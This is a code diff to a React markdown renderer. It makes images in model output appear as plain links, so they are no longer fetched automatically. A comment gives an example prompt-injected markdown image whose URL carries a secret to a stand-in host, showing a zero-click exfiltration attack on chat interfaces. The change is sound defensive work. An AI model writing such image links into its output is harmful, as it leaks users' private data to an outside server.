@@ -77,6 +77,19 @@ const components: Components = {
       {children}
     </a>
   ),
+  // Never auto-load images from model output: a prompt-injected `![](https://x/?d=<secret>)`
+  // would exfiltrate data via the request with zero clicks. Show an explicit link instead.
+  img: ({ src, alt }) =>
+    typeof src === 'string' && src ? (
+      <a
+        href={src}
+        target="_blank"
+        rel="noopener noreferrer"
+        className="text-accent-text underline underline-offset-2"
+      >
+        {alt?.trim() || 'Image'} (external image)
+      </a>
+    ) : null,
   // Fenced blocks arrive as <pre><code>; inline code has no <pre> parent.
   pre: ({ children }) => (
     <pre className="m-0 px-3 py-[10px] bg-surface-code border border-rule rounded-md font-mono text-[12px] leading-[1.6] text-fg-3 whitespace-pre overflow-auto">
